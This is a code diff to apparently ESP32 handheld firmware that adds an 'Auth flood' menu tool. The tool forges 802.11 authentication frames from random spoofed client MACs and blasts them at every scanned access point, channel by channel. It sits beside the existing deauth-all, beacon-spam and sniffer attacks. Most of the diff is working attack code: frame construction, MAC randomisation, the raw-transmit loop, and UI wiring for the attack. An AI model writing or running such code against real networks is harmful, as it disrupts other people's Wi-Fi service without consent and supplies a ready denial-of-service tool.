@@ -93,6 +93,25 @@ static void buildDeauthFrame(uint8_t *f, const uint8_t *bssid) {
     f[24] = 7;                   // reason: class 3 frame received
 }
 
+// Authentication frame: open system request forged with a random client MAC
+static void buildAuthFrame(uint8_t *f, const uint8_t *bssid, const uint8_t *sta) {
+    memset(f, 0, 30);
+    f[0] = 0xB0;                 // management: authentication
+    memcpy(f + 4, bssid, 6);     // DA: AP
+    memcpy(f + 10, sta, 6);      // SA: random client
+    memcpy(f + 16, bssid, 6);    // BSSID: AP
+    f[26] = 0x01;                // auth transaction sequence: 1
+    // f[24..25] auth algorithm: 0 (open), f[28..29] status: 0 (success)
+}
+
+// Random locally administered (unicast) MAC address
+static void randomMac(uint8_t *mac) {
+    for (int i = 0; i < 6; i++) {
+        mac[i] = (uint8_t)random(0, 256);
+    }
+    mac[0] = (uint8_t)((mac[0] & 0xFE) | 0x02);
+}
+
 // Beacon frame with SSID, channel and supported rates
 static size_t buildBeaconFrame(uint8_t *f, const uint8_t *bssid, const char *ssid,
                                uint8_t ch, uint16_t seq) {
@@ -243,6 +262,8 @@ void WifiApp::formatSsid(const String &src, char *dst, size_t dstSize) {
 // Tools start / stop
 // ---------------------------------------------------------------------------
 void WifiApp::startScan(AfterScan after) {
+    // Remember where to go back if the scan is cancelled
+    _scanReturn = (_state == ST_TARGET_MENU) ? ST_TARGET_MENU : ST_MENU;
     rawStop();
     _afterScan = after;
     _state = ST_SCANNING;
@@ -295,6 +316,18 @@ void WifiApp::startCapture() {
 void WifiApp::startDeauthAll() {
     rawStart();
     _state = ST_DEAUTH_ALL;
+    _hopIdx = 0;
+    _pkts = 0;
+    _chan = (uint8_t)_nets[0].channel;
+    setChannel(_chan);
+    _lastTxMs = millis();
+    _lastDrawMs = millis();
+    _dirty = true;
+}
+
+void WifiApp::startAuthFlood() {
+    rawStart();
+    _state = ST_AUTH_FLOOD;
     _hopIdx = 0;
     _pkts = 0;
     _chan = (uint8_t)_nets[0].channel;
@@ -552,6 +585,9 @@ void WifiApp::update() {
                 memset(_nets[n].bssid, 0, 6);
             }
             _nets[n].channel = (int8_t)WiFi.channel(i);
+            if (_nets[n].channel < 1 || _nets[n].channel > 13) {
+                _nets[n].channel = 1; // guard against invalid channel
+            }
             _nets[n].rssi = WiFi.RSSI(i);
             n++;
         }
@@ -574,6 +610,8 @@ void WifiApp::update() {
         Serial.printf("[WIFI] scan: %d networks\n", n);
         if (_afterScan == AFTER_DEAUTH_ALL && n > 0) {
             startDeauthAll();
+        } else if (_afterScan == AFTER_AUTH_FLOOD && n > 0) {
+            startAuthFlood();
         } else {
             _state = ST_SCAN_LIST;
             _dirty = true;
@@ -671,6 +709,39 @@ void WifiApp::update() {
         break;
     }
 
+    case ST_AUTH_FLOOD: {
+        if (_count <= 0) {
+            stopAttack();
+            _state = ST_MENU;
+            _dirty = true;
+            break;
+        }
+        if (now - _lastTxMs >= 12) {
+            _lastTxMs = now;
+            const int idx = _hopIdx % _count;
+            const uint8_t ch = (uint8_t)_nets[idx].channel;
+            if (ch != _chan) {
+                _chan = ch;
+                setChannel(ch);
+            }
+            for (int k = 0; k < 4; k++) {
+                uint8_t sta[6];
+                randomMac(sta);
+                uint8_t f[30];
+                buildAuthFrame(f, _nets[idx].bssid, sta);
+                if (esp_wifi_80211_tx(WIFI_IF_STA, f, 30, true) == ESP_OK) {
+                    _pkts++;
+                }
+            }
+            _hopIdx = (_hopIdx + 1) % _count;
+        }
+        if (now - _lastDrawMs >= 250) {
+            _lastDrawMs = now;
+            _dirty = true;
+        }
+        break;
+    }
+
     case ST_BEACON: {
         if (now - _lastHopMs >= 300) {
             _lastHopMs = now;
@@ -726,7 +797,7 @@ void WifiApp::onRotate(int32_t delta) {
     if (_state == ST_MENU) {
         int sel = _menuSel + delta;
         if (sel < 0) sel = 0;
-        if (sel > 3) sel = 3;
+        if (sel > 4) sel = 4;
         if (sel != _menuSel) {
             _menuSel = sel;
             _dirty = true;
@@ -772,6 +843,8 @@ void WifiApp::onSelect() {
         } else if (_menuSel == 1) {
             startScan(AFTER_DEAUTH_ALL); // fresh list, then attack
         } else if (_menuSel == 2) {
+            startScan(AFTER_AUTH_FLOOD); // fresh list, then attack
+        } else if (_menuSel == 3) {
             startBeacon();
         } else {
             startSniffer();
@@ -810,6 +883,7 @@ void WifiApp::onSelect() {
         break;
 
     case ST_DEAUTH_ALL:
+    case ST_AUTH_FLOOD:
     case ST_BEACON:
     case ST_SNIFFER:
         stopAttack();
@@ -826,6 +900,13 @@ bool WifiApp::onBack() {
     switch (_state) {
     case ST_MENU:
         return true; // close the app
+
+    case ST_SCANNING:
+        WiFi.scanDelete();
+        WiFi.mode(WIFI_OFF);
+        _state = _scanReturn;
+        _dirty = true;
+        return false;
 
     case ST_SCAN_LIST:
         _state = ST_MENU;
@@ -846,6 +927,7 @@ bool WifiApp::onBack() {
         return false;
 
     case ST_DEAUTH_ALL:
+    case ST_AUTH_FLOOD:
     case ST_BEACON:
     case ST_SNIFFER:
         stopAttack();
@@ -928,6 +1010,13 @@ void WifiApp::render() {
         snprintf(l2, sizeof(l2), "Channel: %d", (int)_chan);
         snprintf(l3, sizeof(l3), "Packets: %lu", (unsigned long)_pkts);
         display.drawInfoScreen("Deauth all", l1, l2, l3, "OK=stop  Top=back");
+        break;
+
+    case ST_AUTH_FLOOD:
+        snprintf(l1, sizeof(l1), "Networks: %d", _count);
+        snprintf(l2, sizeof(l2), "Channel: %d", (int)_chan);
+        snprintf(l3, sizeof(l3), "Frames: %lu", (unsigned long)_pkts);
+        display.drawInfoScreen("Auth flood", l1, l2, l3, "OK=stop  Top=back");
         break;
 
     case ST_BEACON:
